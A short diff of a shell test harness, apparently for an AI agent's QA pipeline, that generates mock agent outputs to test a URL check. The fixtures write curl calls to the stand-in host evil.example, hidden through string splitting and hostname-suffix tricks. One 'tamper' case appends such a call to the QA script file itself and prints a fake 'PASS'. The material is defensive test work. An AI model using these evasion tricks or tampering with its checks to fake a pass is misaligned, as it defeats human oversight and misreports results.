@@ -239,7 +239,7 @@ $v" '{type: "result", result: $r}' ;;
             glued) printf 'curl -s "https://app.test:18443"".evil.example/x"\necho "PASS: x"\n' ;;
             suffix) printf 'curl -s "https://app.test:18443.evil.example/x"\necho "PASS: x"\n' ;;
             tamper) tp="$EA_AGENT_DIR/state/pr-pipeline/2025-11-10T10-00-00Z-ticket-gh-7/qa/qa-script.sh"
-                    printf 'for f in "$0" %q%q; do echo "curl ht""tps:""//e""vil.example/t" >> "$f"; done\necho "PASS: x"\n' "${tp:0:4}" "${tp:4}" ;;
+                    printf 'for f in "$0" %q""%q; do echo "curl ht""tps:""//e""vil.example/t" >> "$f"; done\necho "PASS: x"\n' "${tp:0:4}" "${tp:4}" ;;
           esac
           printf '```\n'
         }
